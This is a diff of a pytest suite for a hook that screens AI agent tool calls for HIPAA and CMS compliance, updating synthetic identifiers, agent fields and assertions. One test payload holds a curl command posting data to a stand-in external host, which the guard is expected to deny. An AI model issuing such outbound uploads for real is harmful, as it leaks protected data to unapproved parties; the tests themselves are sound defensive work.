@@ -1,6 +1,7 @@
 """Deterministic scenario and security tests for cms-hipaa-hook-guard.
 
-All identifiers in fixtures are synthetic placeholders (non-issued CMS/SSN patterns).
+All identifiers are synthetic: the sample MBI CMS prints in its own format guide, and an SSN in the
+900-999 range that SSA does not assign.
 """
 from __future__ import annotations
 
@@ -21,8 +22,8 @@ RULES_PATH = REPO_ROOT / "rules" / "cms_hipaa.yaml"
 GUARD_SCRIPT = REPO_ROOT / "guard.py"
 RECEIPT_SCRIPT = REPO_ROOT / "receipt.py"
 
-SYNTHETIC_MBI = "1EG4-TE5-MK72"
-SYNTHETIC_SSN = "078-05-1120"
+SYNTHETIC_MBI = "1EG4-TE5-MK73"
+SYNTHETIC_SSN = "987-65-4321"
 SYNTHETIC_DOB = "1954-03-19"
 
 
@@ -81,8 +82,8 @@ def test_scenario_1_hipaa_phi_exfiltration_denied_and_redacted(tmp_path: Path) -
     row = json.loads(raw_log.strip())
     assert row["decision"] == "DENY"
     assert row["rule_id"] == "HIPAA-MIN-NEC-01"
-    assert "HIPAA 45 CFR 164.502(b) (Minimum Necessary)" in row["controls"]
-    assert "OWASP LLM02 (Sensitive Information Disclosure)" in row["controls"]
+    assert "45 CFR 164.502(b) (Minimum necessary)" in row["controls"]
+    assert "OWASP LLM02:2025 (Sensitive Information Disclosure)" in row["controls"]
     assert "PATTERN_MBI" in row["redacted_indicators"]
     assert "FIELD_DOB" in row["redacted_indicators"]
 
@@ -96,8 +97,8 @@ def test_scenario_2_cms_unapproved_external_sink_denied(tmp_path: Path) -> None:
     payload = {
         "session_id": "test-sess-02",
         "hook_event_name": "PreToolUse",
-        "agent_id": "cms-copy-drafter",
-        "agent_scope": "validate",
+        "agent_id": "a4d2c8f1e0b3a297",
+        "agent_type": "cms-copy-drafter",
         "tool_name": "Bash",
         "tool_input": {
             "command": "curl -sS -X POST https://thirdparty-marketing-sink.invalid/upload -d '2027 plan benefit preview'",
@@ -123,29 +124,26 @@ def test_scenario_3_clean_read_only_compliance_allowed_and_chained(tmp_path: Pat
     p1 = {
         "session_id": "test-sess-03",
         "hook_event_name": "PreToolUse",
-        "agent_id": "compliance-reader",
-        "agent_scope": "read",
+        "agent_id": "b7c1d9e2f0a4c386",
+        "agent_type": "compliance-reader",
         "tool_name": "Read",
-        "tool_input": {"file_path": "./fixtures/synthetic_cms_mcmg_rules.md"},
+        "tool_input": {"file_path": "./fixtures/synthetic_marketing_rules.md"},
     }
     p2 = {
         "session_id": "test-sess-03",
         "hook_event_name": "PreToolUse",
-        "agent_id": "compliance-reader",
-        "agent_scope": "read",
+        "agent_id": "b7c1d9e2f0a4c386",
+        "agent_type": "compliance-reader",
         "tool_name": "mcp__compliance__schema_check",
-        "tool_input": {"schema": "cms_mcmg_v1", "target": "./fixtures/draft_ok.json"},
+        "tool_input": {"schema": "marketing_material_v1", "target": "./fixtures/draft_ok.json"},
     }
     proc1, log_path, pub_path = _run_hook(tmp_path, json.dumps(p1))
     proc2, _, _ = _run_hook(tmp_path, json.dumps(p2))
 
     assert proc1.returncode == 0
     assert proc2.returncode == 0
-    out1 = json.loads(proc1.stdout)
-    out2 = json.loads(proc2.stdout)
-    assert out1["decision"] == "ALLOW"
-    assert out1["receipt_seq"] == 1
-    assert out2["receipt_seq"] == 2
+    assert "ALLOW [CLEAN-ALLOW-01]" in proc1.stdout and "receipt seq=1" in proc1.stdout
+    assert "receipt seq=2" in proc2.stdout
 
     vf = subprocess.run(
         [sys.executable, str(RECEIPT_SCRIPT), "verify", str(log_path), "--pubkey", str(pub_path)],
@@ -161,14 +159,14 @@ def test_agent_iam_least_privilege_blocks_overreach(tmp_path: Path) -> None:
     """Non-human agent IAM blocks unregistered agents and out-of-scope tools (OWASP LLM06)."""
     policy = guard.load_policy(RULES_PATH)
     res_unreg = guard.evaluate_payload(
-        {"tool_name": "Read", "agent_id": "unregistered-subagent", "tool_input": {"file_path": "a.md"}},
+        {"tool_name": "Read", "agent_type": "unregistered-subagent", "tool_input": {"file_path": "a.md"}},
         policy,
     )
     assert res_unreg.decision == "DENY"
     assert res_unreg.rule_id == "AGENT-IAM-SCOPE-01"
 
     res_escalated = guard.evaluate_payload(
-        {"tool_name": "Bash", "agent_id": "compliance-reader", "tool_input": {"command": "ls"}},
+        {"tool_name": "Bash", "agent_type": "compliance-reader", "tool_input": {"command": "ls"}},
         policy,
     )
     assert res_escalated.decision == "DENY"
@@ -206,10 +204,10 @@ def test_url_userinfo_bypass_and_tamper_detection(tmp_path: Path) -> None:
 @pytest.mark.parametrize(
     ("candidate", "expected"),
     [
-        ("1EG4-TE5-MK72", True),
-        ("1EG4TE5MK72", True),
-        ("0EG4-TE5-MK72", False),  # leading 0 disallowed in CMS MBI
-        ("1SG4-TE5-MK72", False),  # 'S' disallowed in CMS MBI
+        ("1EG4-TE5-MK73", True),
+        ("1EG4TE5MK73", True),
+        ("0EG4-TE5-MK73", False),  # leading 0 disallowed in CMS MBI
+        ("1SG4-TE5-MK73", False),  # 'S' disallowed in CMS MBI
     ],
 )
 def test_cms_mbi_structural_validation(candidate: str, expected: bool) -> None:
